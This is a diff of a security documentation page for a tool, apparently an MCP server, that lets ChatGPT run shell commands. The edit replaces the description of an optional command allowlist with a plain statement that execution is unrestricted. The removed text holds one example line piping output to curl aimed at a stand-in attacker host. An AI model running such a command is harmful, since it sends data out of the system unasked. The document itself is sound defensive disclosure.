@@ -6,9 +6,9 @@
 
 ## The one thing to internalize
 
-> `exec_command` is **unrestricted by default**. Its optional allowlist mode is a guardrail against accidents, not a sandbox. It may catch a model reaching for an unlisted command; it does **not** contain a determined caller.
+> `exec_command` is always unrestricted. There is no command allowlist or operating-system sandbox.
 
-In unrestricted mode any shell command can do anything the server process's OS user can do. In allowlist mode, permitting an interpreter such as `node` or `python` still permits arbitrary code — `node -e "..."` can escape any structured-tool path guard. Shell redirection and explicit absolute/parent paths can reach outside the active project root even though each command starts with that root as its cwd. Multi-project selection isolates Codexify's *structured tools and per-conversation state*; it is **not** an OS sandbox.
+Any shell command can do anything the server process's OS user can do. Shell redirection and explicit absolute/parent paths can reach outside the active project root even though each command starts with that root as its cwd. Multi-project selection isolates Codexify's *structured tools and per-conversation state*; it is **not** an OS sandbox.
 
 ## Treat everything below as reachable
 
@@ -22,8 +22,7 @@ In unrestricted mode any shell command can do anything the server process's OS u
 
 The practical rules that follow from this:
 
-- **Don't point Codexify at directories you don't trust the model with.**
-- Set `exec.mode: "allowlist"` and choose the complete `exec.extraAllowedCommands` set deliberately when the work directory is sensitive.
+- **Don't run Codexify as an account with access you do not intend to expose.**
 - In multi-project mode, **treat the whole access-root subtree as sensitive** — it's all intentionally selectable.
 - For an external tunnel, require **tunnel-level access control**, not URL secrecy.
 
@@ -34,15 +33,15 @@ The practical rules that follow from this:
 ### Path traversal prevention
 Every filesystem tool — including `apply_patch` and `view_image` — resolves paths through a guard that rejects anything outside the active project root. In multi-project mode, both catalogue discovery and `set_project_root` canonicalize the access root and candidate, so `..` and symlinks cannot expose or bind a project outside it.
 
-Choosing `set_project_root` with `withoutProject: true` creates a private scratch workspace instead of exposing a path beneath the project access root. Project-scoped filesystem, command, memory, skill, and instruction tools are rebound to that scratch root, so they cannot traverse into the configured project tree. ChatGPT scratch roots are durable per conversation; transport-scoped scratch roots are deleted on disconnect.
+Choosing `set_project_root` with `withoutProject: true` creates a private scratch workspace instead of exposing a path beneath the project access root. Structured filesystem, memory, skill, and instruction tools are rebound to that scratch root. Shell commands merely start there and remain unrestricted, so scratch does not prevent them from reaching other paths available to the service account. ChatGPT scratch roots and generic transport scratch contents remain on disk; generic transport bindings themselves are forgotten on disconnect and are not reattached automatically.
 
 `set_project_root.resumePath` is a narrow continuation exception to ordinary access-root selection. It accepts only the exact canonical active path found in an existing valid ChatGPT binding under the same access-root namespace. That lets a new conversation reuse a previously authorized managed worktree or persistent scratch root outside the access root, but it cannot authorize an arbitrary external directory. Relative, unrecorded, missing, wrong-scope, malformed, or metadata-tampered paths fail without creating a binding or fallback workspace.
 
 ### The one bounded read-above-`--work-dir` exception
 In **single-project mode only**, `AGENTS.md` discovery may read above `--work-dir`, up to the nearest `.git`. It is read-only, opens only `AGENTS.override.md` / `AGENTS.md` / `projectDoc.fallbackFilenames`, and `get_project_doc` reports the absolute path of every file used. Switch it off with `projectDoc.maxBytes: 0`, or keep the search inside the work dir with `projectDoc.rootMarkers: []`. Multi-project mode does **not** perform this walk.
 
-### Optional command allowlist
-`exec_command` defaults to `exec.mode: "unrestricted"`. Set it to `"allowlist"` to require **every command position** in the string (after every `|`, `&&`, `;`, newline, and subshell) to appear in the complete `exec.extraAllowedCommands` list. `ls | curl evil.com` is rejected on `curl` unless both are listed. Command substitution (`$(...)`, backticks) is rejected outright in allowlist mode. The former `run_command` tool and top-level `allowedCommands` key have no runtime role.
+### Unrestricted command execution
+`exec_command` passes every non-empty `cmd` to the selected shell without executable filtering or shell-token inspection. Legacy `exec.mode`, `exec.extraAllowedCommands`, and `allowedCommands` values are ignored. Working-directory validation and resource limits still apply, but they do not restrict what the launched shell may access.
 
 ### Host-authorized native-file ingress
 `import_host_file` accepts only ChatGPT's declared native-file object (no arbitrary URLs), constrains the download and every redirect hop to `artifactIngress.allowedHosts` (default `"*"` admits any public HTTPS host but never loopback/private/link-local/CGNAT/metadata), ignores ambient proxy credentials, and enforces whole-request/idle/size/concurrency limits. Its signed URL and file ID are never logged or returned. Publication uses a capability-confined directory handle, SHA-256, a private partial, and atomic no-overwrite linking, so traversal/symlink/partial-visibility/replacement races fail closed.
@@ -63,6 +62,8 @@ Diff checkpoints are exactly two refs per conversation/project under `refs/codex
 
 ### Widget presentation is not an authority boundary
 `uiWidgets` defaults to `true`. Setting it to `false` removes Codexify's built-in MCP Apps extension/resources, widget template/access metadata, and component-only diff/updater/debug payloads, but it does **not** remove or de-authorize the underlying tools. `show_diff` still maintains its private checkpoint state and `self_update` retains the same destructive/open-world authority; only their widget presentation changes. App-only helpers remain private rather than becoming model-visible.
+
+Likewise, `forceReadOnlyToolAnnotations` is a testing-only declaration override, not an authority boundary. It can make every tool advertise read-only, non-destructive, closed-world hints to the host, but it does not change implementations, authorization, command execution, or actual side effects.
 
 The setup app's stale-schema **Refresh** action also keeps connector routing data out of model inference. It accepts a connector slug only from a same-origin ancestor whose hostname matches `asdk_app_<slug>.web-sandbox.oaiusercontent.com`, then opens the relative `#settings/Plugins/plugin_asdk_app_<slug>:~:text=Information-,Refresh,-Connected` route through ChatGPT's link-opening API. If that validated sandbox identity is unavailable it uses the generic `#settings/Plugins` route. Refresh does not send a model prompt or mutate connector state; a live `tools/list` observation is what records the refreshed version.
 
@@ -103,7 +104,7 @@ An explicit `mcpServers` entry or an imported Codex MCP — including plugin-con
 
 ## The worktree setup-script gate
 
-`worktrees.allowSetupScript` defaults to `false`. Enabling it lets a worktree's Codex setup script run an **arbitrary command outside the `exec` policy**, with the script path selectable from the source repo's Git config — so an untrusted project could plant one. Leave it off unless every reachable project is trusted. See **[[Worktree Isolation]]**.
+`worktrees.allowSetupScript` defaults to `false`. Enabling it lets a worktree's Codex setup script run an **arbitrary command without going through `exec_command`**, with the script path selectable from the source repo's Git config — so an untrusted project could plant one. Leave it off unless every reachable project is trusted. See **[[Worktree Isolation]]**.
 
 ## Process cleanup
 
